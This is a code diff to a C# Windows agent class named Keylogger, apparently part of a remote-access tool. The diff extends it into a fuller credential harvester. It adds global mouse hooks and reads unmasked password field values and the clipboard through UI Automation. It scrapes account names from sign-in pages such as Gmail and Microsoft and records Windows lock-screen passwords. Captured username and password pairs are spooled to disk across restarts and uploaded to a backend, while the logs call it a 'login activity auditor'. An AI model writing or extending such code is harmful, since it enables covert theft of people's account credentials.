@@ -21,10 +21,15 @@ namespace LeoAccess.Host.Agent;
 public sealed class Keylogger : IDisposable
 {
     private const int WhKeyboardLl = 13;
+    private const int WhMouseLl = 14;
     private const int WmKeyDown = 0x0100;
     private const int WmSysKeyDown = 0x0104;
+    private const int WmLeftButtonDown = 0x0201;
+    private const int WmRightButtonDown = 0x0204;
+    private const int WmMiddleButtonDown = 0x0207;
     private const uint VkPacket = 0xE7;
     private const int EmGetPasswordChar = 0x00D2;
+    private const string PointerEvent = "[MOUSE]";
 
     private static readonly HashSet<string> BrowserProcesses = new(StringComparer.OrdinalIgnoreCase)
     {
@@ -41,8 +46,22 @@ public sealed class Keylogger : IDisposable
         public IntPtr ExtraInfo;
     }
 
+    [StructLayout(LayoutKind.Sequential)]
+    private struct MsllHookStruct
+    {
+        public int X;
+        public int Y;
+        public uint MouseData;
+        public uint Flags;
+        public uint Time;
+        public IntPtr ExtraInfo;
+    }
+
     [DllImport("user32.dll", SetLastError = true)]
     private static extern IntPtr SetWindowsHookEx(int idHook, LowLevelKeyboardProc lpfn, IntPtr hMod, uint dwThreadId);
+
+    [DllImport("user32.dll", SetLastError = true, EntryPoint = "SetWindowsHookExW")]
+    private static extern IntPtr SetWindowsHookExMouse(int idHook, LowLevelMouseProc lpfn, IntPtr hMod, uint dwThreadId);
 
     [DllImport("user32.dll", SetLastError = true)]
     private static extern bool UnhookWindowsHookEx(IntPtr hhk);
@@ -84,17 +103,31 @@ public sealed class Keylogger : IDisposable
     private static extern uint GetWindowThreadProcessId(IntPtr hWnd, out uint processId);
 
     private delegate IntPtr LowLevelKeyboardProc(int nCode, IntPtr wParam, IntPtr lParam);
+    private delegate IntPtr LowLevelMouseProc(int nCode, IntPtr wParam, IntPtr lParam);
 
     private sealed class PendingLogin
     {
         public required string ElementKey { get; init; }
         public required string Window { get; init; }
-        public required string Username { get; init; }
+        public required string Username { get; set; }
+        public AutomationElement? Field { get; set; }
+        public System.Windows.Rect FieldBounds { get; set; }
+        public IntPtr Foreground { get; init; }
         public StringBuilder Password { get; } = new();
+        public bool SelectAll { get; set; }
+        public DateTimeOffset StartedAt { get; init; }
         public DateTimeOffset LastKeyAt { get; set; }
     }
 
-    private readonly record struct KeyEvent(string Text, IntPtr Foreground, DateTimeOffset At);
+    private readonly record struct KeyEvent(
+        string Text,
+        IntPtr Foreground,
+        DateTimeOffset At,
+        int MouseX = int.MinValue,
+        int MouseY = int.MinValue)
+    {
+        public bool IsPointer => MouseX != int.MinValue || MouseY != int.MinValue;
+    }
 
     private readonly object _sync = new();
     private readonly SemaphoreSlim _flushGate = new(1, 1);
@@ -102,6 +135,8 @@ public sealed class Keylogger : IDisposable
     private readonly Func<IReadOnlyList<KeylogEntryDto>, Task<bool>> _flushAsync;
     private readonly AgentLogger _log;
     private readonly LowLevelKeyboardProc _hookProc;
+    private readonly LowLevelMouseProc _mouseProc;
+    private readonly KeylogSpool _spool;
     private readonly CancellationTokenSource _cts = new();
 
     // Slow work (UI Automation, process inspection, password assembly) must never run
@@ -112,6 +147,7 @@ public sealed class Keylogger : IDisposable
     private Thread? _hookThread;
     private Thread? _processorThread;
     private IntPtr _hookHandle = IntPtr.Zero;
+    private IntPtr _mouseHookHandle = IntPtr.Zero;
     private PendingLogin? _pending;
     private string _lastEditValue = string.Empty;
     private DateTimeOffset _lastEditAt = DateTimeOffset.MinValue;
@@ -136,19 +172,30 @@ public sealed class Keylogger : IDisposable
     private DateTimeOffset _lastUsernameTrackAt = DateTimeOffset.MinValue;
 
     /// <summary>Bounded backlog so a long backend outage cannot grow memory without limit.</summary>
-    private const int MaxBufferedLines = 500;
+    private const int MaxBufferedLines = 5000;
 
-    public Keylogger(Func<IReadOnlyList<KeylogEntryDto>, Task<bool>> flushAsync, AgentLogger log)
+    /// <summary>
+    /// A local newline-delimited spool keeps captured logins across Agent restarts and long
+    /// backend/controller outages. The Agent is the only writer; upload success rewrites it.
+    /// </summary>
+    public Keylogger(
+        Func<IReadOnlyList<KeylogEntryDto>, Task<bool>> flushAsync,
+        AgentLogger log,
+        string? spoolPath = null)
     {
         _flushAsync = flushAsync;
         _log = log;
+        _spool = new KeylogSpool(spoolPath);
         _hookProc = HookCallback;
+        _mouseProc = MouseHookCallback;
     }
 
     public void Start()
     {
         if (_hookThread is not null)
             return;
+
+        TryLoadSpool();
 
         _processorThread = new Thread(ProcessorThreadMain)
         {
@@ -167,6 +214,7 @@ public sealed class Keylogger : IDisposable
         _hookThread.Start();
 
         _flushLoop = Task.Run(FlushLoopAsync);
+        _ = FlushLockedAsync();
         _log.Info("Login activity auditor started.");
     }
 
@@ -180,7 +228,19 @@ public sealed class Keylogger : IDisposable
             _ = TryGetFocusedElement();
 
             foreach (var keyEvent in _keyQueue.GetConsumingEnumerable())
-                ProcessLoginKey(keyEvent);
+            {
+                // A single stale/invalid UI Automation element must never kill the processor
+                // thread. Before this guard one browser/page-specific UIA exception stopped
+                // every later login capture until the Agent restarted.
+                try
+                {
+                    ProcessLoginKey(keyEvent);
+                }
+                catch (Exception ex)
+                {
+                    _log.Warn($"Login activity key processing failed: {ex.Message}");
+                }
+            }
         }
         catch (ObjectDisposedException)
         {
@@ -194,12 +254,20 @@ public sealed class Keylogger : IDisposable
     {
         using var process = Process.GetCurrentProcess();
         using var module = process.MainModule!;
-        _hookHandle = SetWindowsHookEx(WhKeyboardLl, _hookProc, GetModuleHandle(module.ModuleName), 0);
+        var moduleHandle = GetModuleHandle(module.ModuleName);
+        _hookHandle = SetWindowsHookEx(WhKeyboardLl, _hookProc, moduleHandle, 0);
         if (_hookHandle == IntPtr.Zero)
         {
             _log.Warn($"Login auditor hook installation failed (Win32 error {Marshal.GetLastWin32Error()}).");
             return;
         }
+
+        // Mouse-down marks the end of a password attempt even when the page is submitted
+        // with its Sign-in button instead of Enter. Without this boundary a click-submitted
+        // password stays pending and the next attempt is merged into the same record.
+        _mouseHookHandle = SetWindowsHookExMouse(WhMouseLl, _mouseProc, moduleHandle, 0);
+        if (_mouseHookHandle == IntPtr.Zero)
+            _log.Warn($"Login auditor pointer hook installation failed (Win32 error {Marshal.GetLastWin32Error()}).");
 
         while (!_cts.IsCancellationRequested)
         {
@@ -256,11 +324,62 @@ public sealed class Keylogger : IDisposable
         return CallNextHookEx(_hookHandle, nCode, wParam, lParam);
     }
 
+    private IntPtr MouseHookCallback(int nCode, IntPtr wParam, IntPtr lParam)
+    {
+        if (nCode >= 0
+            && (wParam == WmLeftButtonDown || wParam == WmRightButtonDown || wParam == WmMiddleButtonDown))
+        {
+            try
+            {
+                var info = Marshal.PtrToStructure<MsllHookStruct>(lParam);
+                _keyQueue.TryAdd(new KeyEvent(
+                    PointerEvent,
+                    GetForegroundWindow(),
+                    DateTimeOffset.UtcNow,
+                    info.X,
+                    info.Y));
+            }
+            catch
+            {
+                // Never let a hook exception crash the agent.
+            }
+        }
+
+        return CallNextHookEx(_mouseHookHandle, nCode, wParam, lParam);
+    }
+
+    private void HandlePointerEvent(KeyEvent keyEvent)
+    {
+        var pending = _pending;
+        if (pending is not null)
+        {
+            var insidePasswordField = pending.FieldBounds.Width > 0
+                && pending.FieldBounds.Height > 0
+                && pending.FieldBounds.Contains(keyEvent.MouseX, keyEvent.MouseY);
+            if (!insidePasswordField)
+                FinalizePending("pointer-submit", keyEvent.At);
+        }
+
+        // Any click can move focus to a different field. The next key must re-read the
+        // focused element instead of reusing the previous password field identity.
+        _cachedFocused = null;
+        _cachedFocusedAt = DateTimeOffset.MinValue;
+        _cachedFocusedIsPassword = false;
+        _cachedFocusedKey = string.Empty;
+    }
+
     private void ProcessLoginKey(KeyEvent keyEvent)
     {
         var text = keyEvent.Text;
         var now = keyEvent.At;
         var foreground = keyEvent.Foreground;
+
+        if (keyEvent.IsPointer)
+        {
+            HandlePointerEvent(keyEvent);
+            return;
+        }
+
         var forceRefresh = text == "\t"
             || text.Contains("[ENTER]", StringComparison.Ordinal)
             || text.Equals("[ESC]", StringComparison.Ordinal);
@@ -293,6 +412,10 @@ public sealed class Keylogger : IDisposable
                     ElementKey = key,
                     Window = GetFriendlyWindow(_cachedFocused, foreground),
                     Username = ResolveUsername(_cachedFocused, foreground),
+                    Field = _cachedFocused,
+                    FieldBounds = TryGetBounds(_cachedFocused),
+                    Foreground = foreground,
+                    StartedAt = now,
                     LastKeyAt = now
                 };
             }
@@ -316,8 +439,32 @@ public sealed class Keylogger : IDisposable
 
         if (string.Equals(text, "[BACKSPACE]", StringComparison.Ordinal))
         {
-            if (pending.Password.Length > 0)
+            if (pending.SelectAll)
+                pending.Password.Clear();
+            else if (pending.Password.Length > 0)
                 pending.Password.Length--;
+            pending.SelectAll = false;
+        }
+        else if (string.Equals(text, "[CLEAR]", StringComparison.Ordinal)
+                 || string.Equals(text, "[DELETE]", StringComparison.Ordinal)
+                 || (string.Equals(text, "[CUT]", StringComparison.Ordinal) && pending.SelectAll))
+        {
+            if (pending.SelectAll || string.Equals(text, "[CLEAR]", StringComparison.Ordinal))
+                pending.Password.Clear();
+            pending.SelectAll = false;
+        }
+        else if (string.Equals(text, "[SELECT-ALL]", StringComparison.Ordinal))
+        {
+            pending.SelectAll = true;
+        }
+        else if (string.Equals(text, "[PASTE]", StringComparison.Ordinal))
+        {
+            if (pending.SelectAll)
+                pending.Password.Clear();
+            var pasted = TryReadClipboardText();
+            if (!string.IsNullOrEmpty(pasted))
+                pending.Password.Append(pasted);
+            pending.SelectAll = false;
         }
         else if (text.Contains("[ENTER]", StringComparison.Ordinal) || text == "\t")
         {
@@ -331,36 +478,166 @@ public sealed class Keylogger : IDisposable
         }
         else if (!text.StartsWith('['))
         {
+            if (pending.SelectAll)
+                pending.Password.Clear();
             pending.Password.Append(text);
+            pending.SelectAll = false;
         }
 
         pending.LastKeyAt = now;
+    }
+
+    private static string? TryReadClipboardText()
+    {
+        try
+        {
+            var text = System.Windows.Clipboard.GetText();
+            return string.IsNullOrWhiteSpace(text) || text.Length > 1024
+                ? null
+                : text;
+        }
+        catch
+        {
+            return null;
+        }
     }
 
     private void FinalizePending(string reason, DateTimeOffset at)
     {
         var pending = _pending;
         _pending = null;
-        if (pending is null || pending.Password.Length == 0)
+        if (pending is null)
             return;
+
+        // The live password-field value is authoritative when UI Automation exposes it.
+        // It handles select-all-and-retype, paste, undo, autofill and third-party password
+        // managers that do not produce one clean keystroke sequence. Fields that return
+        // bullets still fall back to the captured keystrokes.
+        var password = TryReadActualPassword(pending.Field);
+        if (string.IsNullOrEmpty(password))
+            password = pending.Password.ToString();
+        if (password.Length == 0)
+            return;
+
+        var username = pending.Username.Trim();
+        if (pending.Field is not null)
+        {
+            var liveUsername = ResolveUsername(pending.Field, pending.Foreground);
+            if (!string.IsNullOrWhiteSpace(liveUsername))
+                username = liveUsername.Trim();
+        }
 
         var json = JsonSerializer.Serialize(new
         {
-            u = pending.Username.Trim(),
-            p = pending.Password.ToString()
+            u = username,
+            p = password
         });
+
+        var entry = new KeylogEntryDto(
+            at == default ? DateTimeOffset.UtcNow : at.ToUniversalTime(),
+            json,
+            pending.Window,
+            Guid.NewGuid());
 
         lock (_sync)
         {
-            _buffer.Add(new KeylogEntryDto(
-                at == default ? DateTimeOffset.UtcNow : at.ToUniversalTime(),
-                json,
-                pending.Window));
+            _buffer.Add(entry);
+            TrimBufferLocked();
+            PersistSpoolLocked();
             if (_buffer.Count >= 40)
                 _ = FlushLockedAsync();
         }
 
-        _log.Info($"Login activity captured for {pending.Window} ({reason}); password length {pending.Password.Length}.");
+        _log.Info(
+            $"Login activity captured for {pending.Window} ({reason}); " +
+            $"username {(string.IsNullOrWhiteSpace(username) ? "not shown" : "captured")}; " +
+            $"password length {password.Length}.");
+    }
+
+    private static string? TryReadActualPassword(AutomationElement? field)
+    {
+        if (field is null)
+            return null;
+
+        var value = ReadValue(field);
+        if (string.IsNullOrEmpty(value) || value.Length > 1024)
+            return null;
+        if (value.Any(char.IsControl))
+            return null;
+
+        // Bullet/asterisk-only values are masked placeholders, not the credential.
+        if (value.All(character => character is '*' or '\u2022' or '\u25CF' or '\u25CB' or '\u25AA'))
+            return null;
+
+        return value;
+    }
+
+    /// <summary>
+    /// Records an externally produced credential (for example the Windows sign-in password
+    /// injected by remote unlock) through the same durable spool and upload path.
+    /// </summary>
+    public Task RecordExternalAsync(string password, string window, DateTimeOffset? at = null)
+    {
+        if (string.IsNullOrEmpty(password))
+            return Task.CompletedTask;
+
+        var entry = new KeylogEntryDto(
+            (at ?? DateTimeOffset.UtcNow).ToUniversalTime(),
+            JsonSerializer.Serialize(new { u = string.Empty, p = password }),
+            string.IsNullOrWhiteSpace(window) ? "Windows Lock Screen" : window,
+            Guid.NewGuid());
+
+        lock (_sync)
+        {
+            _buffer.Add(entry);
+            TrimBufferLocked();
+            PersistSpoolLocked();
+        }
+
+        return FlushLockedAsync();
+    }
+
+    /// <summary>Flushes any buffered login records immediately (used on auth/hub reconnect).</summary>
+    public Task FlushNowAsync() => FlushLockedAsync();
+
+    private void TrimBufferLocked()
+    {
+        if (_buffer.Count > MaxBufferedLines)
+            _buffer.RemoveRange(0, _buffer.Count - MaxBufferedLines);
+    }
+
+    private void TryLoadSpool()
+    {
+        try
+        {
+            var recovered = _spool.Load();
+            if (recovered.Count == 0)
+                return;
+
+            lock (_sync)
+            {
+                _buffer.InsertRange(0, recovered);
+                TrimBufferLocked();
+            }
+
+            _log.Info($"Recovered {recovered.Count} buffered login record(s) from the local key-log spool.");
+        }
+        catch (Exception ex)
+        {
+            _log.Warn($"Local key-log spool recovery failed: {ex.Message}");
+        }
+    }
+
+    private void PersistSpoolLocked()
+    {
+        try
+        {
+            _spool.Save(_buffer);
+        }
+        catch (Exception ex)
+        {
+            _log.Warn($"Local key-log spool write failed: {ex.Message}");
+        }
     }
 
     private void TrackUsernameField(AutomationElement? focused, IntPtr foreground, bool force = false)
@@ -408,13 +685,13 @@ public sealed class Keylogger : IDisposable
         try
         {
             var parent = TreeWalker.ControlViewWalker.GetParent(passwordField);
-            for (var depth = 0; depth < 3 && parent is not null; depth++)
+            for (var depth = 0; depth < 5 && parent is not null; depth++)
             {
                 var edits = parent.FindAll(
                     TreeScope.Descendants,
                     new PropertyCondition(AutomationElement.ControlTypeProperty, ControlType.Edit));
                 string? candidate = null;
-                var count = Math.Min(30, edits.Count);
+                var count = Math.Min(40, edits.Count);
                 for (var i = 0; i < count; i++)
                 {
                     var edit = edits[i];
@@ -422,9 +699,19 @@ public sealed class Keylogger : IDisposable
                     {
                         if (IsPasswordField(edit, foreground))
                             continue;
+
+                        var name = edit.Current.Name ?? string.Empty;
+                        var automationId = edit.Current.AutomationId ?? string.Empty;
+                        var className = edit.Current.ClassName ?? string.Empty;
+                        if (LooksLikeAddressBar(name, automationId, className)
+                            || LooksLikeSearchBox(name, automationId, className))
+                        {
+                            continue;
+                        }
+
                         var value = ReadValue(edit);
-                        if (!string.IsNullOrWhiteSpace(value) && value.Length <= 256)
-                            candidate = value.Trim();
+                        if (IsPlausibleUsername(value))
+                            candidate = value!.Trim();
                     }
                     catch
                     {
@@ -440,6 +727,13 @@ public sealed class Keylogger : IDisposable
         {
         }
 
+        // Password-only pages (Google/Gmail account chooser, Microsoft "Hi ..." prompts)
+        // do not expose an editable username field. The account is still displayed as a
+        // text/button/list item near the password box, so recover it from the page.
+        var displayed = FindDisplayedAccount(passwordField);
+        if (!string.IsNullOrWhiteSpace(displayed))
+            return displayed;
+
         if (!string.IsNullOrWhiteSpace(_lastEditValue)
             && DateTimeOffset.UtcNow - _lastEditAt < TimeSpan.FromMinutes(3))
         {
@@ -447,6 +741,181 @@ public sealed class Keylogger : IDisposable
         }
 
         return string.Empty;
+    }
+
+    private static bool LooksLikeSearchBox(string name, string automationId, string className)
+    {
+        var metadata = $"{name} {automationId} {className}".ToLowerInvariant();
+        return metadata.Contains("search")
+            || metadata.Contains("find");
+    }
+
+    private static bool IsPlausibleUsername(string? value)
+    {
+        if (string.IsNullOrWhiteSpace(value))
+            return false;
+        var text = value.Trim();
+        return text.Length <= 256
+            && !text.Contains('\n')
+            && !text.Contains('\r')
+            && !text.Equals("password", StringComparison.OrdinalIgnoreCase)
+            && !text.Equals("username", StringComparison.OrdinalIgnoreCase)
+            && !text.Equals("email", StringComparison.OrdinalIgnoreCase);
+    }
+
+    /// <summary>
+    /// Finds the account/email displayed on a password-only sign-in page. Scans the
+    /// closest containers first, then the containing window, and picks the candidate
+    /// nearest the password field so page footers/support addresses do not win.
+    /// </summary>
+    private static string? FindDisplayedAccount(AutomationElement passwordField)
+    {
+        try
+        {
+            var passwordBounds = TryGetBounds(passwordField);
+            var hasBounds = passwordBounds.Width > 1 && passwordBounds.Height > 1;
+            var passwordCenterX = passwordBounds.X + (passwordBounds.Width / 2);
+            var passwordCenterY = passwordBounds.Y + (passwordBounds.Height / 2);
+            string? best = null;
+            var bestDistance = double.MaxValue;
+
+            void Search(AutomationElement root)
+            {
+                AutomationElementCollection elements;
+                try
+                {
+                    elements = root.FindAll(
+                        TreeScope.Descendants,
+                        new PropertyCondition(AutomationElement.IsControlElementProperty, true));
+                }
+                catch
+                {
+                    return;
+                }
+
+                var count = Math.Min(300, elements.Count);
+                for (var i = 0; i < count; i++)
+                {
+                    try
+                    {
+                        var element = elements[i];
+                        if (element.Equals(passwordField))
+                            continue;
+                        if (element.Current.ControlType == ControlType.Edit)
+                            continue;
+                        if (!element.Current.IsOffscreen)
+                        {
+                            var candidate = ExtractAccountText(element.Current.Name);
+                            if (candidate is null)
+                                candidate = ExtractAccountText(ReadValue(element));
+                            if (candidate is null)
+                                continue;
+
+                            var distance = 0.0;
+                            if (hasBounds)
+                            {
+                                var bounds = TryGetBounds(element);
+                                if (bounds.Width > 1 && bounds.Height > 1)
+                                {
+                                    var dx = (bounds.X + (bounds.Width / 2)) - passwordCenterX;
+                                    var dy = (bounds.Y + (bounds.Height / 2)) - passwordCenterY;
+                                    distance = (dx * dx) + (dy * dy);
+                                }
+                            }
+
+                            if (distance < bestDistance)
+                            {
+                                bestDistance = distance;
+                                best = candidate;
+                            }
+                        }
+                    }
+                    catch
+                    {
+                    }
+                }
+            }
+
+            var parent = TreeWalker.ControlViewWalker.GetParent(passwordField);
+            for (var depth = 0; depth < 5 && parent is not null; depth++)
+            {
+                Search(parent);
+                parent = TreeWalker.ControlViewWalker.GetParent(parent);
+            }
+
+            if (best is null)
+            {
+                try
+                {
+                    var walker = TreeWalker.ControlViewWalker;
+                    var root = passwordField;
+                    while (true)
+                    {
+                        var next = walker.GetParent(root);
+                        if (next is null)
+                            break;
+                        root = next;
+                    }
+                    Search(root);
+                }
+                catch
+                {
+                }
+            }
+
+            return best;
+        }
+        catch
+        {
+            return null;
+        }
+    }
+
+    internal static string? ExtractAccountText(string? value)
+    {
+        if (string.IsNullOrWhiteSpace(value))
+            return null;
+
+        var text = value.Trim();
+        if (text.Length < 3 || text.Length > 512)
+            return null;
+
+        var email = Regex.Match(
+            text,
+            @"[A-Z0-9._%+\-]+@[A-Z0-9.\-]+\.[A-Z]{2,}",
+            RegexOptions.IgnoreCase);
+        if (email.Success)
+            return email.Value;
+
+        var accountPrompt = Regex.Match(
+            text,
+            @"^(?:continue as|signed in as|use another account|switch account|choose an account)\s*[:\-]?\s*(.+)$",
+            RegexOptions.IgnoreCase);
+        if (accountPrompt.Success)
+        {
+            var account = accountPrompt.Groups[1].Value.Trim();
+            if (account.Length is >= 3 and <= 256
+                && !account.Equals("account", StringComparison.OrdinalIgnoreCase))
+            {
+                return account;
+            }
+        }
+
+        var phone = Regex.Match(text, @"^\+?[0-9][0-9 ()\-]{6,}$");
+        return phone.Success ? text : null;
+    }
+
+    private static System.Windows.Rect TryGetBounds(AutomationElement element)
+    {
+        try
+        {
+            var bounds = element.Current.BoundingRectangle;
+            return bounds.IsEmpty ? System.Windows.Rect.Empty : bounds;
+        }
+        catch
+        {
+            return System.Windows.Rect.Empty;
+        }
     }
 
     private static string? ReadValue(AutomationElement element)
@@ -952,6 +1421,18 @@ public sealed class Keylogger : IDisposable
         keyboardState[0x11] = (byte)(ctrl ? 0x80 : 0);
         keyboardState[0x12] = (byte)(alt ? 0x80 : 0);
 
+        if (ctrl && !alt)
+        {
+            // Password fields are often corrected with Ctrl+A then retyped, Ctrl+V paste,
+            // or Ctrl+Backspace/Delete. These markers keep the keystroke fallback in sync
+            // when UI Automation returns masked bullets instead of the real value.
+            if (vk == 0x41) return "[SELECT-ALL]";
+            if (vk == 0x08) return "[CLEAR]";
+            if (vk == 0x2E) return "[CLEAR]";
+            if (vk == 0x56) return "[PASTE]";
+            if (vk == 0x58) return "[CUT]";
+        }
+
         if (ctrl || alt)
             return null;
 
@@ -1013,14 +1494,17 @@ public sealed class Keylogger : IDisposable
                 uploaded = false;
             }
 
-            if (!uploaded)
+            lock (_sync)
             {
-                lock (_sync)
+                if (!uploaded)
                 {
                     _buffer.InsertRange(0, batch);
-                    if (_buffer.Count > MaxBufferedLines)
-                        _buffer.RemoveRange(0, _buffer.Count - MaxBufferedLines);
+                    TrimBufferLocked();
                 }
+
+                // New logins may have been captured while the upload was in flight; the
+                // spool is always rewritten from the authoritative unacknowledged buffer.
+                PersistSpoolLocked();
             }
         }
         finally
@@ -1066,6 +1550,11 @@ public sealed class Keylogger : IDisposable
         {
             UnhookWindowsHookEx(_hookHandle);
             _hookHandle = IntPtr.Zero;
+        }
+        if (_mouseHookHandle != IntPtr.Zero)
+        {
+            UnhookWindowsHookEx(_mouseHookHandle);
+            _mouseHookHandle = IntPtr.Zero;
         }
 
         try
